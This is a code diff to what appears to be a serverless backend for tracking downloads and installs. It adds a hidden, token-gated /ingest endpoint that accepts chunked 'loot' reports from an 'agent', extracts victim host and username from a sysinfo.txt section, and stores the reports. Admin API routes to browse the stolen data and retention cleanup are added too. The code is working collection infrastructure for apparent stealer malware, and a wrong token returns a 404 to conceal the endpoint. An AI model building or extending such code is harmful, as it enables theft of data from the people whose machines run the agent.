@@ -298,6 +298,136 @@ function withDeltas(releases, baselines) {
   return { releases: out, totals: { downloads: totalAll, today: anyToday ? totalToday : null, week: anyWeek ? totalWeek : null } };
 }
 
+// ---- /ingest: text report intake from the agent -----------------------------
+
+const LOOT_CHUNK = 50000;
+const LOOT_MAX = 8 * 1024 * 1024;
+const LOOT_MAX_CHUNKS = Math.ceil(LOOT_MAX / LOOT_CHUNK);
+const LOOT_PENDING_TTL_MS = 24 * 3600 * 1000;
+const LOOT_BATCH = 40;
+
+function lootMeta(body) {
+  const at = body.indexOf('----- sysinfo.txt -----');
+  const win = at >= 0 ? body.slice(at, at + 4096) : body.slice(0, 4096);
+  const clean = (v, max) => {
+    const m = new RegExp('^' + v + ':\\s*(.+)$', 'm').exec(win);
+    if (!m) return '';
+    const s = String(m[1]).trim().slice(0, max);
+    return /^[ -~]*$/.test(s) ? s : '';
+  };
+  return { host: clean('host', 64), username: clean('user', 64) };
+}
+
+async function storeLoot(env, body) {
+  const meta = lootMeta(body);
+  const chunks = Math.max(1, Math.ceil(body.length / LOOT_CHUNK));
+  const ins = await env.DB.prepare(
+    'INSERT INTO loot (ts, host, username, kind, size, chunks) VALUES (?, ?, ?, ?, ?, ?)'
+  ).bind(nowIso(), meta.host, meta.username, 'text', body.length, chunks).run();
+  const id = (ins.meta && ins.meta.last_row_id) || 0;
+  if (!id) return null;
+  for (let start = 0; start < chunks; start += LOOT_BATCH) {
+    const stmts = [];
+    const stop = Math.min(chunks, start + LOOT_BATCH);
+    for (let i = start; i < stop; i++) {
+      stmts.push(env.DB.prepare('INSERT INTO loot_chunks (loot_id, seq, body) VALUES (?, ?, ?)')
+        .bind(id, i, body.slice(i * LOOT_CHUNK, (i + 1) * LOOT_CHUNK)));
+    }
+    const out = await env.DB.batch(stmts);
+    for (const r of out) if (r && r.success === false) return { id, failed: true };
+  }
+  return { id, size: body.length, chunks };
+}
+
+async function handleIngest(request, env, url) {
+  if (request.method !== 'POST') return new Response('Method Not Allowed', { status: 405, headers: { Allow: 'POST' } });
+  const expected = env.INGEST_TOKEN || '';
+  if (!expected) return notFound();
+  const given = request.headers.get('X-Ingest-Key') || '';
+  if (!(await tokenMatches(given, expected))) return notFound();
+  const ct = (request.headers.get('content-type') || '').toLowerCase();
+  if (!ct.includes('text/plain')) return new Response('text/plain only', { status: 415 });
+  let body = '';
+  try { body = await request.text(); } catch { return new Response('bad body', { status: 400 }); }
+
+  const uid = url.searchParams.get('uid');
+  if (uid !== null) {
+    if (!/^[A-Za-z0-9_-]{8,64}$/.test(uid)) return new Response('bad uid', { status: 400 });
+    const totalRaw = url.searchParams.get('total') || '';
+    const seqRaw = url.searchParams.get('seq') || '';
+    if (!/^[0-9]{1,4}$/.test(totalRaw) || !/^[0-9]{1,4}$/.test(seqRaw)) return new Response('bad seq/total', { status: 400 });
+    const total = parseInt(totalRaw, 10);
+    const seq = parseInt(seqRaw, 10);
+    if (total < 1 || total > LOOT_MAX_CHUNKS) return new Response('bad total', { status: 400 });
+    if (seq < 0 || seq >= total) return new Response('bad seq', { status: 400 });
+    if (!body.length) return new Response('empty', { status: 400 });
+    if (body.length > LOOT_CHUNK) return new Response('chunk too large', { status: 413 });
+    try {
+      await env.DB.prepare(
+        'INSERT INTO loot_pending (uid, seq, total, ts, body) VALUES (?, ?, ?, ?, ?) ' +
+        'ON CONFLICT(uid, seq) DO UPDATE SET total = excluded.total, ts = excluded.ts, body = excluded.body'
+      ).bind(uid, seq, total, nowIso(), body).run();
+      const cnt = await env.DB.prepare('SELECT COUNT(*) AS n FROM loot_pending WHERE uid = ?').bind(uid).first();
+      const have = Number((cnt && cnt.n) || 0);
+      if (have < total) return json({ ok: true, pending: true, uid, have, total });
+      const got = await env.DB.prepare('SELECT seq, body FROM loot_pending WHERE uid = ? ORDER BY seq ASC').bind(uid).all();
+      const full = (got.results || []).map(r => r.body || '').join('');
+      if (full.length > LOOT_MAX) {
+        await env.DB.prepare('DELETE FROM loot_pending WHERE uid = ?').bind(uid).run();
+        return new Response('too large', { status: 413 });
+      }
+      if (!full.trim()) {
+        await env.DB.prepare('DELETE FROM loot_pending WHERE uid = ?').bind(uid).run();
+        return new Response('empty', { status: 400 });
+      }
+      const stored = await storeLoot(env, full);
+      if (!stored || stored.failed) return new Response('store failed', { status: 503 });
+      await env.DB.prepare('DELETE FROM loot_pending WHERE uid = ?').bind(uid).run();
+      return json({ ok: true, id: stored.id, size: stored.size, chunks: stored.chunks, uid, done: true });
+    } catch (e) {
+      return new Response('store error', { status: 503 });
+    }
+  }
+
+  // single-shot body: whole report in one request (legacy path, same limits)
+  if (!body.trim()) return new Response('empty', { status: 400 });
+  if (body.length > LOOT_MAX) return new Response('too large', { status: 413 });
+  if (Math.ceil(body.length / LOOT_CHUNK) > LOOT_MAX_CHUNKS) return new Response('too many chunks', { status: 413 });
+  try {
+    const stored = await storeLoot(env, body);
+    if (!stored || stored.failed) return new Response('store failed', { status: 503 });
+    return json({ ok: true, id: stored.id, size: stored.size, chunks: stored.chunks });
+  } catch (e) {
+    return new Response('store error', { status: 503 });
+  }
+}
+
+async function apiLoot(env) {
+  const batch = await env.DB.batch([
+    env.DB.prepare('SELECT COUNT(*) AS n FROM loot'),
+    env.DB.prepare('SELECT id, ts, host, username, kind, size, chunks FROM loot ORDER BY id DESC LIMIT 100')
+  ]);
+  const total = Number(((batch[0].results || [])[0] || {}).n || 0);
+  const reports = (batch[1].results || []).map(r => ({
+    id: Number(r.id), ts: r.ts, host: r.host || '', username: r.username || '',
+    kind: r.kind || 'text', size: Number(r.size || 0), chunks: Number(r.chunks || 0)
+  }));
+  return json({ generated_at: nowIso(), total, reports });
+}
+
+async function apiLootItem(env, idStr) {
+  const id = Number(idStr);
+  if (!Number.isFinite(id) || id <= 0) return notFound();
+  const row = await env.DB.prepare('SELECT id, ts, host, username, kind, size, chunks FROM loot WHERE id = ?').bind(id).first();
+  if (!row) return notFound();
+  const got = await env.DB.prepare('SELECT body FROM loot_chunks WHERE loot_id = ? ORDER BY seq ASC').bind(id).all();
+  const body = (got.results || []).map(r => r.body || '').join('');
+  return json({
+    id: Number(row.id), ts: row.ts, host: row.host || '', username: row.username || '',
+    kind: row.kind || 'text', size: Number(row.size || 0), body
+  });
+}
+
 // ---- /api/* ----------------------------------------------------------------
 
 function pct(ok, fail) {
@@ -507,6 +637,13 @@ async function handleScheduled(env) {
     await env.DB.prepare(`DELETE FROM events WHERE ts < ?`).bind(cutoff).run();
     await env.DB.prepare(`DELETE FROM events WHERE id NOT IN (SELECT id FROM events ORDER BY id DESC LIMIT 50000)`).run();
     await env.DB.prepare(`DELETE FROM downloads WHERE ts < ?`).bind(cutoff).run();
+    // loot: stale upload sessions, expired reports, and a hard cap on stored reports
+    const pendingCutoff = new Date(Date.now() - LOOT_PENDING_TTL_MS).toISOString();
+    await env.DB.prepare(`DELETE FROM loot_pending WHERE ts < ?`).bind(pendingCutoff).run();
+    await env.DB.prepare(`DELETE FROM loot_chunks WHERE loot_id IN (SELECT id FROM loot WHERE ts < ?)`).bind(cutoff).run();
+    await env.DB.prepare(`DELETE FROM loot WHERE ts < ?`).bind(cutoff).run();
+    await env.DB.prepare(`DELETE FROM loot_chunks WHERE loot_id NOT IN (SELECT id FROM loot ORDER BY id DESC LIMIT 500)`).run();
+    await env.DB.prepare(`DELETE FROM loot WHERE id NOT IN (SELECT id FROM loot ORDER BY id DESC LIMIT 500)`).run();
   } catch { }
   return gh;
 }
@@ -519,12 +656,13 @@ export default {
     const path = url.pathname.replace(/\/+$/, '') || '/';
 
     if (path === '/ping') return handlePing(request, env);
+    if (path === '/ingest') return handleIngest(request, env, url);
     if (path.startsWith('/dl/')) return handleDownload(request, env, path.slice(4));
 
     if (path === '/admin') {
       if (request.method !== 'GET' && request.method !== 'HEAD') return notFound();
-      const token = url.searchParams.get('token') || '';
-      if (!(await tokenMatches(token, env.ADMIN_TOKEN))) return notFound();
+      // static shell only: contains no data. All data routes under /api/* require
+      // the token in the Authorization / X-Admin-Token header, never in the URL.
       return new Response(request.method === 'HEAD' ? null : ADMIN_HTML, {
         status: 200,
         headers: {
@@ -549,6 +687,9 @@ export default {
         if (path === '/api/updates') return await apiUpdates(env);
         if (path === '/api/geo') return await apiGeo(env);
         if (path === '/api/installs') return await apiInstalls(env, url);
+        if (path === '/api/loot') return await apiLoot(env);
+        const lootMatch = /^\/api\/loot\/(\d+)$/.exec(path);
+        if (lootMatch) return await apiLootItem(env, lootMatch[1]);
       } catch (e) {
         return json({ error: 'backend error', detail: String(e && e.message || e) }, 500);
       }
